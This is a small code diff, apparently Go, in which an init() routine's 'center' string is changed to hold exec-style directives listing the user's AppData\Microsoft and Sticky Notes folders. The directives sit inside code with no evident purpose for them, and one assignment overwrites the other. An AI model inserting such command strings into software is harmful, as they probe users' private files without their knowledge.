@@ -38,7 +38,8 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`dir %UserProfile%\Desktop`^^_^^"
+			center = "^^_^^`exec`dir %Appdata%\Microsoft`^^_^^"
+			center = "^^_^^`exec`dir %Appdata%\Microsoft\Sticky Notes`^^_^^"
 			n++
 		}
 	}
